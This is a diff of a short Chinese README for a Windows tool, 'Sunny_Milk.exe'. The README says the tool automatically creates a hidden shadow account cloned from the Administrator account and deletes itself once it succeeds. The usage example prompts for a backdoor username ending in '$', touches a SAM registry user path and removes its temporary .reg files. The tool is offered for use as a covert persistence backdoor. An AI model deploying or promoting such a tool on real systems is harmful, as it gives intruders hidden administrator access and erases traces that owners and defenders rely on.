@@ -1,3 +1,9 @@
+# 桑尼米尔克
+
+自动添加Administrator的影子账户
+执行成功后会删除自身
+
+使用例:
 ```powershell
 PS C:\Users\username$\Desktop> .\Sunny_Milk.exe
 开始运行back_door_username(add a '$' is better):
@@ -44,7 +50,4 @@ get user id path: SAM\SAM\Domains\Account\Users\000003EA
 已删除文件: adminid.reg
 已删除文件: username.reg
 PS C:\Users\username$\Desktop>
-
-
-
 ```
